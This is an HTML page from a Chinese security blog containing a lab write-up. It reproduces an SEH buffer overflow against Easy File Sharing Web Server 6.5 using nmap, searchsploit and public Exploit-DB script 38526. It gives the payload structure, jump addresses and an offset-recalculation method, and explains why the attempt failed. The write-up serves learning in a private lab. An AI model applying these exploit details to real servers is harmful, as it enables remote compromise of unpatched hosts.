@@ -1,0 +1,447 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8" />
+    <title>Easy File Sharing Web Server 漏洞复现与分析 | elden_lord的博客</title>
+    <meta name="author" content="Elden Lord" />
+    <meta name="description" content="" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>ELDEN_LORD的博客</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;ELDEN_LORD的博客</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+            <div class="article">
+    <div>
+        <h1>Easy File Sharing Web Server 漏洞复现与分析</h1>
+    </div>
+    <div class="info">
+        <span class="date">
+            <span class="icon">
+                <i class="fa-solid fa-calendar fa-fw"></i>
+            </span>
+            2026/12/6
+        </span>
+        
+        <span class="category">
+            <a href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">
+                <span class="icon">
+                    <i class="fa-solid fa-bookmark fa-fw"></i>
+                </span>
+                网络安全
+            </a>
+        </span>
+        
+        
+        <span class="tags">
+            <span class="icon">
+                <i class="fa-solid fa-tags fa-fw"></i>
+            </span>
+            
+            
+            <span class="tag">
+                
+                <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #ff7d73">
+                    渗透测试
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" style="color: #03a9f4">
+                    漏洞复现
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/Easy-File-Sharing/" style="color: #ffa2c4">
+                    Easy File Sharing
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/SEH/" style="color: #03a9f4">
+                    SEH
+                </a>
+            </span>
+            
+        </span>
+        
+    </div>
+    
+    <div class="content" v-pre>
+        <blockquote>
+<p>环境：Kali（VMware，<code>192.168.15.128</code>）→ 靶机 Windows（宿主机，<code>192.168.15.1</code>）上的 Easy File Sharing Web Server。</p>
+</blockquote>
+<hr>
+<h2 id="一、实验环境"><a href="#一、实验环境" class="headerlink" title="一、实验环境"></a>一、实验环境</h2><table>
+<thead>
+<tr>
+<th>角色</th>
+<th>系统</th>
+<th>IP</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>攻击机</td>
+<td>Kali Linux 2026.2（VMware）</td>
+<td><code>192.168.15.128</code></td>
+<td>与靶机同处 VMnet8（NAT）网段</td>
+</tr>
+<tr>
+<td>靶机</td>
+<td>Windows（VMware 宿主机）</td>
+<td><code>192.168.15.1</code></td>
+<td>EFSS 绑 <code>0.0.0.0:80</code> &#x2F; <code>0.0.0.0:443</code></td>
+</tr>
+<tr>
+<td>服务</td>
+<td>Easy File Sharing Web Server</td>
+<td>端口 <code>80</code>（HTTP）&#x2F; <code>443</code>（SSL）</td>
+<td><code>fsws.exe</code> 文件版本 <strong>6.5.0.0</strong></td>
+</tr>
+</tbody></table>
+<p>靶机侧的确认依据（安装目录 <code>option.ini</code>）：</p>
+<pre><code class="language-ini">[Server]
+Port=80
+SslPort=443
+URL=http://192.168.15.1
+</code></pre>
+<hr>
+<span id="more"></span>
+
+<h2 id="二、步骤一：信息收集（nmap-端口与服务识别）"><a href="#二、步骤一：信息收集（nmap-端口与服务识别）" class="headerlink" title="二、步骤一：信息收集（nmap 端口与服务识别）"></a>二、步骤一：信息收集（nmap 端口与服务识别）</h2><h3 id="1-端口扫描"><a href="#1-端口扫描" class="headerlink" title="1. 端口扫描"></a>1. 端口扫描</h3><pre><code class="language-bash">sudo nmap -sS -Pn -n -p 80,443 192.168.15.1
+</code></pre>
+<p>结果（图 1）：</p>
+<p><img src="/images/efss/01-nmap.png" alt="nmap 端口扫描"></p>
+<pre><code class="language-text">Nmap scan report for 192.168.15.1
+Host is up (0.00023s latency).
+
+PORT    STATE SERVICE
+80/tcp  open  http
+443/tcp open  https
+MAC Address: 00:50:56:C0:00:08 (VMware)
+
+Nmap done: 1 IP address (1 host up) scanned in 0.14 seconds
+</code></pre>
+<h3 id="2-服务指纹"><a href="#2-服务指纹" class="headerlink" title="2. 服务指纹"></a>2. 服务指纹</h3><pre><code class="language-bash">curl -I http://192.168.15.1
+</code></pre>
+<pre><code class="language-text">HTTP/1.0 200 OK
+Set-Cookie: SESSIONID=-1
+Server: Easy File Sharing Web Server v5.5
+Content-Type: text/html
+Content-Length: 12447
+Last-Modified: Fri, 11 May 2012 10:11:48 GMT
+</code></pre>
+<p>需要 nmap 侧的识别结果时：</p>
+<pre><code class="language-bash">sudo nmap -sV -Pn -n -p 80 192.168.15.1
+</code></pre>
+<blockquote>
+<p>HTTP 头里的 <code>v5.5</code> 是 EFSS 写死在响应头里的字符串，不是真实版本。真实版本看 <code>fsws.exe</code> 的文件属性 —— 我这里是 <strong>6.5.0.0</strong>，这决定了后面选哪个 EXP。</p>
+</blockquote>
+<hr>
+<h2 id="三、步骤二：searchsploit-检索公开-EXP"><a href="#三、步骤二：searchsploit-检索公开-EXP" class="headerlink" title="三、步骤二：searchsploit 检索公开 EXP"></a>三、步骤二：searchsploit 检索公开 EXP</h2><pre><code class="language-bash">searchsploit easy file sharing
+</code></pre>
+<p><img src="/images/efss/02-searchsploit.png" alt="searchsploit 结果"></p>
+<p>结果里针对 Web Server 的条目不少，按版本可以这样对应：</p>
+<table>
+<thead>
+<tr>
+<th>目标版本</th>
+<th>Exploit</th>
+<th>路径</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Web Server 6.8</td>
+<td>Remote Stack Buffer Overflow</td>
+<td><code>windows/remote/33352.py</code></td>
+</tr>
+<tr>
+<td>Web Server 6.9</td>
+<td>USERID Remote Buffer Overflow</td>
+<td><code>windows/remote/37951.py</code></td>
+</tr>
+<tr>
+<td>Web Server 7.2</td>
+<td>Remote SEH Buffer Overflow</td>
+<td><code>windows/remote/38526.py</code></td>
+</tr>
+<tr>
+<td>Web Server 7.2</td>
+<td>‘POST’ Remote Buffer Overflow</td>
+<td><code>windows/remote/42165.py</code> &#x2F; <code>42186.py</code></td>
+</tr>
+</tbody></table>
+<p>我选了 <strong>38526.py</strong>（Audit0r，2015-10-23），因为它是这批里最典型的 SEH 溢出，原理和课堂上讲的栈&#x2F;SEH 劫持一致。</p>
+<pre><code class="language-bash">searchsploit -m windows/remote/38526.py     # 拷到当前目录再改，exploitdb 目录是只读的
+sed -n &#39;1,40p&#39; 38526.py
+</code></pre>
+<hr>
+<h2 id="四、步骤三：漏洞利用"><a href="#四、步骤三：漏洞利用" class="headerlink" title="四、步骤三：漏洞利用"></a>四、步骤三：漏洞利用</h2><pre><code class="language-bash">python2 /usr/share/exploitdb/exploits/windows/remote/38526.py 192.168.15.1 80
+</code></pre>
+<p><img src="/images/efss/03-exploit.png" alt="执行 EXP"></p>
+<pre><code class="language-text">[+]Connecting to192.168.15.1
+[+]Sending the Calc....
+</code></pre>
+<p>38526 的溢出点在 <code>/changeuser.ghp</code>，载荷放在 Cookie 的 <code>UserID</code> 里：4059 字节填充 + next SEH（<code>\xeb\x06\x90\x90</code>）+ SEH handler（<code>0x10017743</code>）+ NOP 滑板 + 101 字节 calc shellcode。</p>
+<p>结果：<strong>没弹出计算器</strong>。靶机 80 端口照常响应、<code>calc.exe</code> 未出现，但访问日志里留下了 <code>GET /changeuser.ghp</code> 和那段超长 <code>AAAA…</code>，说明请求确实到达了漏洞端点。</p>
+<hr>
+<h2 id="五、为什么没打通：版本与偏移不匹配"><a href="#五、为什么没打通：版本与偏移不匹配" class="headerlink" title="五、为什么没打通：版本与偏移不匹配"></a>五、为什么没打通：版本与偏移不匹配</h2><p><strong>EXP 找对了漏洞类型，但版本对不上。</strong></p>
+<table>
+<thead>
+<tr>
+<th>项</th>
+<th>我的靶机</th>
+<th>38526 面向</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>EFSS 版本</td>
+<td>6.5.0.0</td>
+<td><strong>7.2</strong></td>
+</tr>
+<tr>
+<td>溢出偏移</td>
+<td>未知（需实测）</td>
+<td>4059</td>
+</tr>
+<tr>
+<td>跳板地址</td>
+<td><code>ImageLoad.dll</code> 有效</td>
+<td><code>0x10017743</code></td>
+</tr>
+<tr>
+<td>触发端点</td>
+<td>存在（<code>/changeuser.ghp</code>）</td>
+<td>同</td>
+</tr>
+</tbody></table>
+<p>跳板地址我在靶机本地静态核对过，本身是有效的：</p>
+<pre><code class="language-text">ImageLoad.dll   ImageBase=0x10000000   DllCharacteristics=0x0000（无 ASLR、无 DEP 标记）
+0x10017743  →  5D 5B C3  =  pop ebp ; pop ebx ; ret
+0x10019798  →  5E 59 C3  =  pop esi ; pop ecx ; ret
+</code></pre>
+<p>所以跳板有效、端点存在、请求也送达了，<strong>唯一未知的是偏移 4059</strong>。6.5 的栈缓冲区大小和 7.2 不同，4059 字节要么没盖到 SEH、要么盖过头，于是”只脏不崩”，什么也没发生。</p>
+<p><code>39009.py</code>（HEAD 请求 SEH，偏移 4061）我也试了，表现一样：载荷 4500 字节发出去，服务照样 200 OK、进程不退。</p>
+<p>正确思路有两个：</p>
+<ol>
+<li><strong>换版本</strong>：装 6.9 或 7.2，直接对应 37951 &#x2F; 38526；</li>
+<li><strong>重算偏移</strong>：Immunity Debugger 附加 <code>fsws.exe</code> → 发 <code>pattern_create 6000</code> 的 UserID → 崩的那一刻看 SEH 链被哪个偏移覆盖 → <code>pattern_offset</code> 算出真实值，替换掉 <code>&quot;A&quot;*4059</code>。</li>
+</ol>
+<p>另外，6.5 更”接近”的其实是 <strong>6.8 的 33352.py</strong> 和 <strong>6.9 的 37951.py</strong>，先试这两个比拿 7.2 的脚本硬打更省事。</p>
+
+    </div>
+    
+    
+    
+    
+    <div id="comment">
+        <div id="giscus-container" class="giscus"></div>
+    </div>
+    
+    
+    
+    
+</div>
+
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2022 - 2026 elden_lord的博客
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;Elden Lord
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <script src="/js/main.js"></script>
+    
+    
+<script
+    src="https://giscus.app/client.js"
+    data-repo="aoligei11172/aoligei11172.github.io"
+    data-repo-id="R_kgDOR5V77g"
+    data-category="General"
+    data-category-id="DIC_kwDOR5V77s4DKNkA"
+    data-mapping="pathname"
+    data-strict="0"
+    data-reactions-enabled="1"
+    data-emit-metadata="0"
+    data-input-position="bottom"
+    data-theme="preferred_color_scheme"
+    data-lang="zh-CN"
+    crossorigin
+    async
+></script>
+
+
+
+
+
+    
+</body>
+</html>
